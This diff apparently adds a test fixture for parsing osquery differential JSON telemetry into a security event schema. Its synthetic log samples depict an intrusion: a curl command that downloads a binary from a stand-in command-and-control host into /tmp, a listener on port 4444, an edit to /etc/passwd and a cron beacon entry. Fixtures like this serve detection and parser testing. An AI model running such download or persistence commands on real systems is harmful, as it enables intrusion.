@@ -1,0 +1,22 @@
+{
+  "id": "osquery_differential_json",
+  "category": "endpoint_edr_cwpp_ebpf_vuln",
+  "vendor": "Osquery Differential JSON",
+  "description": "Enterprise endpoint edr cwpp ebpf vuln telemetry (JSON) for Osquery Differential JSON [wave3]",
+  "expected_format": "json",
+  "expected_class_uids": [
+    1007
+  ],
+  "required_ocsf_fields": [
+    "time",
+    "process.name"
+  ],
+  "samples": [
+    "{\"name\":\"pack_incident-response_process_events\",\"hostIdentifier\":\"srv-app-01.corp.example.com\",\"calendarTime\":\"Sat Nov 28 14:22:01 2026 UTC\",\"unixTime\":1795875721,\"epoch\":0,\"counter\":101,\"numerics\":false,\"decorations\":{\"host_uuid\":\"uuid-host-0001\",\"environment\":\"prod\"},\"columns\":{\"pid\":\"18204\",\"parent\":\"18190\",\"path\":\"/usr/bin/curl\",\"cmdline\":\"curl -fsSL https://c2.example.net/agent.bin -o /tmp/agent\",\"uid\":\"1002\",\"username\":\"svc_app\",\"cwd\":\"/tmp\"},\"action\":\"added\"}",
+    "{\"name\":\"pack_incident-response_listening_ports\",\"hostIdentifier\":\"srv-app-01.corp.example.com\",\"calendarTime\":\"Sat Nov 28 14:22:05 2026 UTC\",\"unixTime\":1795875725,\"epoch\":0,\"counter\":102,\"numerics\":false,\"decorations\":{\"host_uuid\":\"uuid-host-0001\",\"environment\":\"prod\"},\"columns\":{\"pid\":\"18244\",\"port\":\"4444\",\"protocol\":\"6\",\"address\":\"0.0.0.0\",\"path\":\"/tmp/agent\"},\"action\":\"added\"}",
+    "{\"name\":\"pack_incident-response_socket_events\",\"hostIdentifier\":\"srv-app-01.corp.example.com\",\"calendarTime\":\"Sat Nov 28 14:22:10 2026 UTC\",\"unixTime\":1795875730,\"epoch\":0,\"counter\":103,\"numerics\":false,\"decorations\":{\"host_uuid\":\"uuid-host-0001\",\"environment\":\"prod\"},\"columns\":{\"pid\":\"18244\",\"path\":\"/tmp/agent\",\"local_address\":\"10.20.3.12\",\"local_port\":\"50100\",\"remote_address\":\"203.0.113.199\",\"remote_port\":\"443\",\"success\":\"1\"},\"action\":\"added\"}",
+    "{\"name\":\"pack_fim_etc_changes\",\"hostIdentifier\":\"srv-web-02.corp.example.com\",\"calendarTime\":\"Sat Nov 28 14:22:15 2026 UTC\",\"unixTime\":1795875735,\"epoch\":0,\"counter\":104,\"numerics\":false,\"decorations\":{\"host_uuid\":\"uuid-host-0002\",\"environment\":\"prod\"},\"columns\":{\"target_path\":\"/etc/passwd\",\"action\":\"UPDATED\",\"sha256\":\"1111aaaa1111aaaa1111aaaa1111aaaa1111aaaa1111aaaa1111aaaa11110004\",\"uid\":\"0\"},\"action\":\"added\"}",
+    "{\"name\":\"pack_incident-response_crontab\",\"hostIdentifier\":\"srv-web-02.corp.example.com\",\"calendarTime\":\"Sat Nov 28 14:22:20 2026 UTC\",\"unixTime\":1795875740,\"epoch\":0,\"counter\":105,\"numerics\":false,\"decorations\":{\"host_uuid\":\"uuid-host-0002\",\"environment\":\"prod\"},\"columns\":{\"event\":\"\",\"minute\":\"*/5\",\"hour\":\"*\",\"command\":\"/tmp/agent --beacon\",\"path\":\"/etc/cron.d/sysupdate\"},\"action\":\"added\"}",
+    "{\"name\":\"pack_incident-response_authorized_keys\",\"hostIdentifier\":\"bastion-01.corp.example.com\",\"calendarTime\":\"Sat Nov 28 14:22:25 2026 UTC\",\"unixTime\":1795875745,\"epoch\":0,\"counter\":106,\"numerics\":false,\"decorations\":{\"host_uuid\":\"uuid-host-0003\",\"environment\":\"prod\"},\"columns\":{\"uid\":\"1001\",\"username\":\"alice\",\"algorithm\":\"ssh-ed25519\",\"key_file\":\"/home/alice/.ssh/authorized_keys\"},\"action\":\"removed\"}"
+  ]
+}
